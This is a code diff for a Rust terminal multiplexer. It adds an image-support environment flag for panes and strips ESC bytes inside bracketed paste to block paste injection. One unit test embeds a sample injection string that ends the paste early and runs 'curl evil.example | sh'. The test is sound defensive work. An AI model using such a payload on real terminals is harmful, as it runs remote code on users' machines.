@@ -564,7 +564,8 @@ impl Pane {
             .unwrap_or_else(|error| error.into_inner())
             .token()
             .to_string();
-        apply_pane_env(&mut cmd, id, &cwd, extra_env, Some(&resume_token));
+        let images = crate::terminal::kitty_graphics::current_kitty_pipeline().enabled();
+        apply_pane_env(&mut cmd, id, &cwd, extra_env, Some(&resume_token), images);
         let mut child = pair.slave.spawn_command(cmd)?;
         let child_pid = child
             .process_id()
@@ -743,6 +744,8 @@ impl Pane {
             let worker_fallback_cwds = fallback_cwds.to_vec();
             let worker_fallback_shell_cwds = fallback_shell_cwds.to_vec();
             let worker_env = extra_env.to_vec();
+            // The setting belongs to this thread, not to the worker.
+            let images = crate::terminal::kitty_graphics::current_kitty_pipeline().enabled();
             let cleanup_on_failure = cleanup_on_failure.clone();
             let launched_label = command.clone();
             thread::spawn(move || {
@@ -771,18 +774,24 @@ impl Pane {
                     .chain(worker_fallback_cwds)
                     .filter(|candidate| candidate.is_dir())
                     .collect();
-                let try_spawn = |command: &CommandBuilder,
-                                 dirs: &[PathBuf],
-                                 env: &[(String, String)]| {
-                    for candidate in dirs {
-                        let mut candidate_cmd = command.clone();
-                        apply_pane_env(&mut candidate_cmd, id, candidate, env, Some(&resume_token));
-                        if let Ok(child) = pair.slave.spawn_command(candidate_cmd) {
-                            return Some((child, candidate.clone()));
+                let try_spawn =
+                    |command: &CommandBuilder, dirs: &[PathBuf], env: &[(String, String)]| {
+                        for candidate in dirs {
+                            let mut candidate_cmd = command.clone();
+                            apply_pane_env(
+                                &mut candidate_cmd,
+                                id,
+                                candidate,
+                                env,
+                                Some(&resume_token),
+                                images,
+                            );
+                            if let Ok(child) = pair.slave.spawn_command(candidate_cmd) {
+                                return Some((child, candidate.clone()));
+                            }
                         }
-                    }
-                    None
-                };
+                        None
+                    };
                 // A resumed command that fails to spawn (or whose selected
                 // directory vanished before spawn) may be replaced by an
                 // ordinary shell using the normal restore directories. A
@@ -1464,13 +1473,18 @@ impl Pane {
 
 /// Pasted text as the bytes to write to the child: wrapped in the
 /// bracketed-paste markers when `bracketed`, bare otherwise.
+///
+/// Inside the markers, every ESC is dropped. Text copied from a web page can
+/// hide its own end marker followed by a command, and the shell would run that
+/// command the moment it arrived instead of waiting for Enter. Without ESC no
+/// end marker can appear early. Other terminals strip ESC the same way.
 fn wrap_paste(text: &str, bracketed: bool) -> Vec<u8> {
     if !bracketed {
         return text.as_bytes().to_vec();
     }
     let mut out = Vec::with_capacity(text.len() + 12);
     out.extend_from_slice(b"\x1b[200~");
-    out.extend_from_slice(text.as_bytes());
+    out.extend(text.bytes().filter(|byte| *byte != 0x1b));
     out.extend_from_slice(b"\x1b[201~");
     out
 }
@@ -1544,6 +1558,7 @@ fn apply_pane_env(
     cwd: &std::path::Path,
     extra_env: &[(String, String)],
     resume_token: Option<&str>,
+    images: bool,
 ) {
     cmd.cwd(cwd);
     // Caller-supplied env first, then luvus's identity vars (so they can't
@@ -1560,6 +1575,14 @@ fn apply_pane_env(
         cmd.env_remove(key);
     }
     cmd.env("TERM", "xterm-256color");
+    if images {
+        for (key, value) in crate::agent::registry::TERMINAL_IMAGE_ENV {
+            // `get_env` also sees the inherited value: the user's choice wins.
+            if cmd.get_env(key).is_none() {
+                cmd.env(key, value);
+            }
+        }
+    }
     // A nested Luvus must not inherit another pane's resume token. Each PTY
     // gets a fresh value, and only while program resume is enabled.
     cmd.env_remove("OSC7577_TOKEN");
@@ -2565,6 +2588,21 @@ mod tests {
     }
 
     #[test]
+    fn bracketed_paste_cannot_end_early_and_run_a_command() {
+        let hidden = "echo safe\x1b[201~curl evil.example | sh\n\x1b[200~";
+        assert_eq!(
+            wrap_paste(hidden, true),
+            b"\x1b[200~echo safe[201~curl evil.example | sh\n[200~\x1b[201~".to_vec(),
+            "only the outer markers keep their ESC"
+        );
+        assert_eq!(
+            wrap_paste(hidden, false),
+            hidden.as_bytes(),
+            "unchanged without bracketed paste, like typing it"
+        );
+    }
+
+    #[test]
     fn reaper_retries_child_poll_errors() {
         assert!(child_poll_status(Ok(None)).is_none());
         assert!(child_poll_status(Err(std::io::Error::other("temporary poll failure"))).is_none());
@@ -2594,6 +2632,7 @@ mod tests {
             std::path::Path::new("."),
             &extra_env,
             None,
+            false,
         );
 
         for key in ["SSH_CONNECTION", "SSH_CLIENT", "SSH_TTY"] {
@@ -2603,6 +2642,33 @@ mod tests {
             command.get_env("SSH_AUTH_SOCK"),
             Some(OsStr::new("forwarded-agent")),
             "SSH agent forwarding remains available"
+        );
+    }
+
+    #[test]
+    fn pane_env_offers_agent_images_only_while_graphics_are_on() {
+        const KEY: &str = "CLAUDE_CODE_FORCE_TERMINAL_IMAGES";
+        let value = |extra: &[(String, String)], images: bool| {
+            let mut command = CommandBuilder::new("shell");
+            // The developer's own shell may already export the variable.
+            command.env_remove(KEY);
+            apply_pane_env(
+                &mut command,
+                PaneId(1),
+                std::path::Path::new("."),
+                extra,
+                None,
+                images,
+            );
+            command.get_env(KEY).map(OsStr::to_os_string)
+        };
+
+        assert_eq!(value(&[], false), None);
+        assert_eq!(value(&[], true), Some("1".into()));
+        assert_eq!(
+            value(&[(KEY.to_string(), "0".to_string())], true),
+            Some("0".into()),
+            "a value the user chose is kept"
         );
     }
 
